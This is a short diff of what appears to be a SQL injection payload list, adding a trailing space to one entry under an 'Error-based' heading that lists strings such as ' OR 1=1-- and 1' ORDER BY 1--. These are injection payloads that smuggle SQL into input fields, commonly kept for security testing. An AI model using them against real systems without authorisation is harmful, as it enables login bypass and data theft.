@@ -3,7 +3,7 @@
 
 
 # Error-based (force errors)
-' OR 1=1--
+' OR 1=1-- 
 " OR 1=1--
 ') OR 1=1--
 1' ORDER BY 1--
